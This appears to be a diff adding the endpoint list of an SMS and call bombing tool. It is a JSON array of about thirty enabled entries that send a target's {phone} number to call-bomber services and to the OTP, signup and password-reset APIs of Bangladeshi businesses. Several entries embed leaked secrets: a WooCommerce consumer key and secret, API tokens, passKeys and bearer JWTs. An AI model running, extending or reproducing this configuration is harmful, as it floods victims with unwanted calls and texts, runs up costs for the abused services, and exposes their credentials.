@@ -1,0 +1,718 @@
+[
+    {
+        "name": "W8Team sipcal call1",
+        "url": "https://w8team.top/api/sipcal/call1.php?number={phone}",
+        "method": "GET",
+        "mode": "call",
+        "body_type": "NONE",
+        "phone_format": "AS_IS",
+        "headers": {},
+        "payload": {},
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "Paglahost SMS+call BOMBAR999",
+        "url": "https://api.paglahost.shop/SMS+call_BOMBAR999/index.php?password=xapk200&phone={phone}",
+        "method": "GET",
+        "mode": "call",
+        "body_type": "NONE",
+        "phone_format": "AS_IS",
+        "headers": {},
+        "payload": {},
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "Rakabro devbd",
+        "url": "https://rakabro.devbd.my.id/api.php?key=VipUser01&number={phone}",
+        "method": "GET",
+        "mode": "call",
+        "body_type": "NONE",
+        "phone_format": "AS_IS",
+        "headers": {},
+        "payload": {},
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "sipcal1 onrender",
+        "url": "https://sipcal1.onrender.com/call_random_user?num={phone}",
+        "method": "GET",
+        "mode": "call",
+        "body_type": "NONE",
+        "phone_format": "AS_IS",
+        "headers": {},
+        "payload": {},
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "sip1 onrender",
+        "url": "https://sip1.onrender.com/call_random_user?num={phone}",
+        "method": "GET",
+        "mode": "call",
+        "body_type": "NONE",
+        "phone_format": "AS_IS",
+        "headers": {},
+        "payload": {},
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API2 - KhaasFood OTP",
+        "url": "https://api.khaasfood.com/api/app/one-time-passwords/token?username={phone}",
+        "method": "GET",
+        "mode": "sms",
+        "body_type": "NONE",
+        "phone_format": "AS_IS",
+        "headers": {
+            "User-Agent": "Mozilla/5.0 (Linux; Android 13; GM1917 Build/SP1A.210812.016; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/130.0.6723.58 Mobile Safari/537.36",
+            "Accept": "application/json, text/plain, */*",
+            "Accept-Encoding": "gzip, deflate, br, zstd",
+            "sec-ch-ua-platform": "\"Android\"",
+            "authorization": "Bearer null",
+            "sec-ch-ua": "\"Chromium\";v=\"130\", \"Android WebView\";v=\"130\", \"Not?A_Brand\";v=\"99\"",
+            "sec-ch-ua-mobile": "?1",
+            "origin": "https://localhost",
+            "x-requested-with": "com.khaasfood",
+            "sec-fetch-site": "cross-site",
+            "sec-fetch-mode": "cors",
+            "sec-fetch-dest": "empty",
+            "referer": "https://localhost/",
+            "accept-language": "en-US,en;q=0.9",
+            "priority": "u=1, i"
+        },
+        "payload": {},
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API4 - Bikroy Phone Login",
+        "url": "https://bikroy.com/data/phone_number_login/verifications/phone_login?phone={phone}",
+        "method": "GET",
+        "mode": "sms",
+        "body_type": "NONE",
+        "phone_format": "AS_IS",
+        "headers": {
+            "accept": "application/json, text/plain, */*",
+            "accept-language": "en",
+            "application-name": "web",
+            "priority": "u=1, i",
+            "referer": "https://bikroy.com/en?login-modal=true&redirect-url=/en",
+            "sec-ch-ua": "\"Chromium\";v=\"124\", \"Google Chrome\";v=\"124\", \"Not-A.Brand\";v=\"99\"",
+            "sec-ch-ua-mobile": "?0",
+            "sec-ch-ua-platform": "\"Windows\"",
+            "sec-fetch-dest": "empty",
+            "sec-fetch-mode": "cors",
+            "sec-fetch-site": "same-origin",
+            "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
+        },
+        "payload": {},
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API26 - Chorcha Auth Check",
+        "url": "https://mujib.chorcha.net/auth/check?phone={phone}",
+        "method": "GET",
+        "mode": "sms",
+        "body_type": "NONE",
+        "phone_format": "AS_IS",
+        "headers": {
+            "accept": "*/*",
+            "x-chorcha-mode": "prod",
+            "x-chorcha-platform": "web"
+        },
+        "payload": {},
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API27 - Wafilife OTP",
+        "url": "https://m-backend.wafilife.com/wp-json/wc/v2/send-otp?p={phone}&consumer_key=ck_e8c5b4a69729dd913dce8be03d7878531f6511ff&consumer_secret=cs_f866e5c6543065daa272504c2eea71044579cff3",
+        "method": "GET",
+        "mode": "sms",
+        "body_type": "NONE",
+        "phone_format": "AS_IS",
+        "headers": {},
+        "payload": {},
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API38 - Bajistar",
+        "url": "https://bajistar.com:1443/public/api/v1/getOtp?recipient=88{phone}",
+        "method": "GET",
+        "mode": "sms",
+        "body_type": "NONE",
+        "phone_format": "AS_IS",
+        "headers": {},
+        "payload": {},
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API12 - BDSTall OTP",
+        "url": "https://www.bdstall.com/userRegistration/save_otp_info/",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "FORM_DATA",
+        "phone_format": "AS_IS",
+        "headers": {
+            "Content-Type": "application/x-www-form-urlencoded"
+        },
+        "payload": {
+            "UserTypeID": "2",
+            "RequestType": "1",
+            "Name": "Md",
+            "Mobile": "{phone}"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API14 - DoctorLive OTP",
+        "url": "https://doctorlivebd.com/api/patient/auth/otpsend",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "FORM_DATA",
+        "phone_format": "REMOVE_LEADING_ZERO",
+        "headers": {
+            "User-Agent": "okhttp/4.10.0",
+            "Connection": "Keep-Alive",
+            "Accept-Encoding": "gzip",
+            "Content-Type": "application/x-www-form-urlencoded"
+        },
+        "payload": {
+            "country_code": "880",
+            "mobile": "{phone}"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API25 - Hishab Express Login",
+        "url": "https://api.hishabexpress.com/login/status",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "FORM_DATA",
+        "phone_format": "AS_IS",
+        "headers": {
+            "user-agent": "Dart/2.19 (dart:io)",
+            "Content-Type": "application/x-www-form-urlencoded"
+        },
+        "payload": {
+            "msisdn": "{phone}",
+            "hash": "Hello"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API33 - Priyoshikkhaloy",
+        "url": "https://app.priyoshikkhaloy.com/api/user/register-login.php",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "FORM_DATA",
+        "phone_format": "AS_IS",
+        "headers": {
+            "Content-Type": "application/x-www-form-urlencoded"
+        },
+        "payload": {
+            "mobile": "{phone}"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API35 - Salextra",
+        "url": "https://salextra.com.bd/customer/checkusernameavailabilityonregistration",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "FORM_DATA",
+        "phone_format": "AS_IS",
+        "headers": {
+            "Content-Type": "application/x-www-form-urlencoded"
+        },
+        "payload": {
+            "username": "{phone}",
+            "loginType": "MOBILE"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API3 - Bioscope Login",
+        "url": "https://api-dynamic.bioscopelive.com/v2/auth/login?country=BD&platform=web&language=en",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "WITH_PLUS_88",
+        "headers": {
+            "accept": "application/json",
+            "accept-language": "en-US,en;q=0.9,ru;q=0.8,zh-TW;q=0.7,zh;q=0.6",
+            "authorization": "",
+            "cache-control": "no-cache",
+            "content-type": "application/json",
+            "origin": "https://www.bioscopeplus.com",
+            "pragma": "no-cache",
+            "priority": "u=1, i",
+            "referer": "https://www.bioscopeplus.com/",
+            "sec-ch-ua": "\"Google Chrome\";v=\"143\", \"Chromium\";v=\"143\", \"Not A(Brand\";v=\"24\"",
+            "sec-ch-ua-mobile": "?0",
+            "sec-ch-ua-platform": "\"Windows\"",
+            "sec-fetch-dest": "empty",
+            "sec-fetch-mode": "cors",
+            "sec-fetch-site": "cross-site",
+            "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+        },
+        "payload": {
+            "number": "{phone}"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API8 - Deeptoplay Login",
+        "url": "https://api.deeptoplay.com/v2/auth/login?country=BD&platform=web&language=en",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "WITH_PLUS_88",
+        "headers": {
+            "accept": "application/json",
+            "accept-language": "en-US,en;q=0.9,ru;q=0.8,zh-TW;q=0.7,zh;q=0.6",
+            "authorization": "",
+            "cache-control": "no-cache",
+            "content-type": "application/json",
+            "origin": "https://www.deeptoplay.com",
+            "pragma": "no-cache",
+            "priority": "u=1, i",
+            "referer": "https://www.deeptoplay.com/",
+            "sec-ch-ua": "\"Google Chrome\";v=\"143\", \"Chromium\";v=\"143\", \"Not A(Brand\";v=\"24\"",
+            "sec-ch-ua-mobile": "?0",
+            "sec-ch-ua-platform": "\"Windows\"",
+            "sec-fetch-dest": "empty",
+            "sec-fetch-mode": "cors",
+            "sec-fetch-site": "same-site",
+            "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+        },
+        "payload": {
+            "number": "{phone}"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API15 - Sheba OTP",
+        "url": "https://accountkit.sheba.xyz/api/shoot-otp",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "WITH_PLUS_88",
+        "headers": {
+            "accept": "application/json, text/plain, */*",
+            "accept-language": "en-US,en;q=0.9,ru;q=0.8,zh-TW;q=0.7,zh;q=0.6",
+            "cache-control": "no-cache",
+            "content-type": "application/json;charset=UTF-8",
+            "custom-headers": "{\"portal-name\":\"customer-web\"}",
+            "origin": "https://www.sheba.xyz",
+            "portal-name": "customer-web",
+            "pragma": "no-cache",
+            "referer": "https://www.sheba.xyz/",
+            "turnstile-token": "1.a9r_Np5m41I5pTpMWMjCOl5P3-zmzRh1hLWaq1gtpDMP9TA1zr3Ws7JzugVEmDIylE93-TpfixBtq2dh2zfST1MAB8GV63YjQFjlSjaetOegH62z4I___BcY1_Zs1uBpDR9fcQkaIdyeYhVaOV84Y4IEBl76W6HoW-er3b2WT9UvvzjyvPf1jST_QLmaEVzO8i7gwyWpMp1EJeYr7kw8ABCSFWRjxMCI-KAiiXBAvRgGRezPin1KpCCgy_feJc9PrrjqH9tQUODTlvXqM00oxI8HPNosc9wyOIn0T_E3ppo1TUqGgEaeRDNWbHnzfrZnYVOessbShD59JNnHSsG8KTLMEWujGPVqNrEO0TKG9O0bCuulfppk52rtAnB1QLgKI2ATD9G7Y2n96LP4gTMESjTzHk_CZvZGXLxzbcX84X2rHCNgrSdUsYb1_VV4Lprp0zVoza-nRe-o4kgTW98fjh6neUO-dWEhtRLvvW-8eoFRnRmMTcVgR9yPL5pTYfBgbRYNAyywYhDIEn-j4WlFpZ8_JeSHuKIVU-qfODpr5i47-QYHpVq2esZj-Fuzd6vB2C2G-fBZ_BVKsNIlPtca0D-cf_EX5qgIlVgq0gM0-thEbwjY8-4QbRQQFgDwlMoPh0WT7LHmNR-2K_fZQegSzlLei3yq3oLoHIaSQ9Efr4M.D7kIKR3eVSMV-VkZv2mOCg.a72715504618abdbf643885c5ec30e09dae6d031bce4d931f931c70b8afaabc6",
+            "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36"
+        },
+        "payload": {
+            "mobile": "{phone}",
+            "app_id": "8329815A6D1AE6DD",
+            "api_token": "nc32Ki0rmPdAP5cnV1vhzg32bEo97zs29WVKFuoxW7z2TNNJsDk6URaMuY64"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API17 - Sindabad OTP",
+        "url": "https://offers.sindabad.com/api/mobile-otp",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "WITH_PLUS_88",
+        "headers": {
+            "Accept": "application/json, text/plain, */*",
+            "Accept-Language": "en-US,en;q=0.9,ru;q=0.8,zh-TW;q=0.7,zh;q=0.6",
+            "Authorization": "Bearer ODdweWQ2OTJwbDNiYjR6azMyazJpenBrdHQ2MjYybnZhc2luZGFiYWRjb21tb3ppbGxhNTAgd2luZG93cyBudCAxMDAgd2luNjQgeDY0IGFwcGxld2Via2l0NTM3MzYga2h0bWwgbGlrZSBnZWNrbyBjaHJvbWUxNDMwMDAgc2FmYXJpNTM3MzZiYW5kb3JjOTRlNjdmYjJhNTlhZjNiNmZhMjFmMjQ0NjNiMjA2MQ==",
+            "Cache-Control": "no-cache",
+            "Connection": "keep-alive",
+            "Content-Type": "application/json",
+            "Origin": "https://sindabad.com",
+            "Pragma": "no-cache",
+            "Referer": "https://sindabad.com/",
+            "Sec-Fetch-Dest": "empty",
+            "Sec-Fetch-Mode": "cors",
+            "Sec-Fetch-Site": "same-site",
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36",
+            "sec-ch-ua": "\"Google Chrome\";v=\"143\", \"Chromium\";v=\"143\", \"Not A(Brand\";v=\"24\"",
+            "sec-ch-ua-mobile": "?0",
+            "sec-ch-ua-platform": "\"Windows\""
+        },
+        "payload": {
+            "key": "c94e67fb2a59af3b6fa21f24463b2061",
+            "mobile": "{phone}"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API19 - Shikho SMS",
+        "url": "https://api.shikho.com/auth/v2/send/sms",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "WITH_880",
+        "headers": {
+            "accept": "application/json, text/plain, */*",
+            "accept-language": "en-US,en;q=0.9,ru;q=0.8,zh-TW;q=0.7,zh;q=0.6",
+            "cache-control": "no-cache",
+            "content-type": "application/json",
+            "origin": "https://shikho.com",
+            "pragma": "no-cache",
+            "referer": "https://shikho.com/",
+            "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36"
+        },
+        "payload": {
+            "phone": "{phone}",
+            "type": "student",
+            "auth_type": "signup",
+            "vendor": "shikho"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API32 - Applink OTP",
+        "url": "https://apps.applink.com.bd/appstore-v4-server/login/otp/request",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "WITH_880",
+        "headers": {
+            "Content-Type": "application/json"
+        },
+        "payload": {
+            "msisdn": "{phone}"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API34 - Kabbik OTP",
+        "url": "https://api.kabbik.com/v1/auth/otpnew",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "WITH_880",
+        "headers": {
+            "Content-Type": "application/json",
+            "authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyX2lkIjoiMjgyMCIsInJvbGUiOjEsImlhdCI6MTY2NTc0NjIyNX0.dSY47sipaGTI_OtsysFWw_kaKZKWHWRtp4vklstVgVc"
+        },
+        "payload": "{\"msisdn\":\"{phone}\",\"currentTimeLong\":{timestamp},\"passKey\":\"qOQNBtVmoTTPVmfn\"}",
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API81 - Kabbik OTP v2",
+        "url": "https://api.kabbik.com/v1/auth/otpnew2",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "WITH_880",
+        "headers": {
+            "Content-Type": "application/json",
+            "authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyX2lkIjoiMjgyMCIsInJvbGUiOjEsImlhdCI6MTY2NTc0NjIyNX0.dSY47sipaGTI_OtsysFWw_kaKZKWHWRtp4vklstVgVc"
+        },
+        "payload": "{\"msisdn\":\"{phone}\",\"currentTimeLong\":{timestamp},\"passKey\":\"GmIRDFRrRyoeLRYq\"}",
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API36 - Sundora",
+        "url": "https://api.sundora.com.bd/api/user/customer/",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "REMOVE_LEADING_ZERO",
+        "headers": {
+            "Content-Type": "application/json"
+        },
+        "payload": {
+            "customer": {
+                "email": "user{phone}@gmail.com",
+                "password": "#bUV?'3*N#7N}.g",
+                "password_confirmation": "#bUV?'3*N#7N}.g",
+                "phone": "+880{phone}",
+                "draft_order_id": null,
+                "first_name": "User",
+                "last_name": "Test",
+                "note": {
+                    "birthday": "",
+                    "gender": "male"
+                },
+                "withTimeout": true,
+                "newsletter_email": true,
+                "newsletter_sms": true
+            }
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API55 - Eat-Z",
+        "url": "https://api.eat-z.com/auth/customer/app-connect",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "REMOVE_LEADING_ZERO",
+        "headers": {
+            "Content-Type": "application/json"
+        },
+        "payload": {
+            "username": "+880{phone}"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API68 - DressUp",
+        "url": "https://dressup.com.bd/wp-json/api/flutter_user/digits/send_otp",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "REMOVE_LEADING_ZERO",
+        "headers": {
+            "Content-Type": "application/json"
+        },
+        "payload": {
+            "country_code": "+880",
+            "mobile": "{phone}",
+            "type": "login",
+            "whatsapp": false
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API88 - Carrybee Forget Password",
+        "url": "https://api-merchant.carrybee.com/api/v2/forget-password",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "REMOVE_LEADING_ZERO",
+        "headers": {
+            "accept": "application/json",
+            "content-type": "application/json"
+        },
+        "payload": {
+            "phone": "+880{phone}"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API1 - RedX Signup",
+        "url": "https://api.redx.com.bd:443/v1/user/signup",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "AS_IS",
+        "headers": {
+            "Content-Type": "application/json"
+        },
+        "payload": {
+            "name": "{phone}",
+            "service": "redx",
+            "phoneNumber": "{phone}"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API5 - Proiojon Signup",
+        "url": "https://billing.proiojon.com/api/v1/auth/sign-up",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "AS_IS",
+        "headers": {
+            "accept": "*/*",
+            "accept-language": "en-US,en;q=0.9,ru;q=0.8,zh-TW;q=0.7,zh;q=0.6",
+            "authorization": "Bearer null",
+            "cache-control": "no-cache",
+            "content-type": "application/json; charset=UTF-8",
+            "latitude": "\"23.542089492895155\"",
+            "longitude": "\"89.1771454546833\"",
+            "origin": "https://proiojon.com",
+            "pragma": "no-cache",
+            "priority": "u=1, i",
+            "referer": "https://proiojon.com/",
+            "sec-ch-ua": "\"Google Chrome\";v=\"143\", \"Chromium\";v=\"143\", \"Not A(Brand\";v=\"24\"",
+            "sec-ch-ua-mobile": "?0",
+            "sec-ch-ua-platform": "\"Windows\"",
+            "sec-fetch-dest": "empty",
+            "sec-fetch-mode": "cors",
+            "sec-fetch-site": "same-site",
+            "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36",
+            "x-localization": "en",
+            "zoneid": "[2]"
+        },
+        "payload": {
+            "name": "{randomName}",
+            "phone": "{phone}",
+            "email": "{randomEmail}",
+            "password": "password123",
+            "ref_code": ""
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    },
+    {
+        "name": "API6 - BeautyBooth Signup",
+        "url": "https://admin.beautybooth.com.bd/api/v2/auth/signup",
+        "method": "POST",
+        "mode": "sms",
+        "body_type": "JSON",
+        "phone_format": "AS_IS",
+        "headers": {
+            "User-Agent": "Dart/2.19 (dart:io)",
+            "Accept": "application/json",
+            "Accept-Encoding": "gzip",
+            "Content-Type": "application/json; charset=utf-8"
+        },
+        "payload": {
+            "phone": "{phone}"
+        },
+        "success_status": [
+            200,
+            201,
+            202
+        ],
+        "enabled": true
+    }
+]
